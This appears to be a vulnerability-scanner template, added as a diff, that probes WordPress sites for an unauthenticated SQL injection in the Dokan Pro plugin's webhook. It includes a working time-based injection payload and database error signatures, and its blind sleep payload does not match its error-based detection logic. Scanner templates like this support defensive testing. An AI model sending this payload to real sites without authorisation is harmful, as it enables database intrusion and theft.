@@ -1,0 +1,90 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0066
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /wp-admin/admin.php?webhook=dokan-moip
+    Headers: ""
+    PostData: '{"env":"1","event":"invoice.created","resource":{"subscription_code":"11111'' and (select 1 from (select sleep( if(1=1,6,0) ))x )=''"}}'
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - wordpress
+Tags:
+  - sqli
+  - info-leak
+  - auth-bypass
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WordPress插件Dokan-Pro存在SQL注入漏洞
+    Description: |-
+      Dokan Pro插件在3.10.3及以下版本中，由于对用户提供的'code'参数缺乏足够的转义处理以及现有SQL查询准备不足，存在SQL注入漏洞。未授权攻击者可通过该漏洞向现有查询中注入额外的SQL语句，进而从数据库中提取敏感信息。
+      注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+      应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+    Solution: 使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+    AffectedProducts: 指纹："/wp-content/plugins/dokan-pro/"
+  en:
+    Name: WordPress Plugin Dokan-Pro SQL Injection Vulnerability
+    Description: |-
+      In versions 3.10.3 and below, the Dokan Pro plugin has a SQL injection vulnerability due to insufficient escaping of the user-supplied 'code' parameter and inadequate preparation of the existing SQL queries. Unauthenticated attackers can exploit this vulnerability to inject additional SQL statements into existing queries, thereby extracting sensitive information from the database.
+      The injected payload causes the database to report an error; a match is declared when the response body shows a database error signature — the error indicates that the injected content reached the SQL syntax layer and the application does not suppress errors.
+      Will not match when the application uses a unified error page / disables verbose errors (use a boolean-based or time-based blind template instead); the error signature list can be extended or trimmed according to the target database dialect.
+    Solution: Use parameterized queries/prepared statements; disable verbose database error output and return a unified error page in production.
+    AffectedProducts: 'Fingerprint: "/wp-content/plugins/dokan-pro/"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
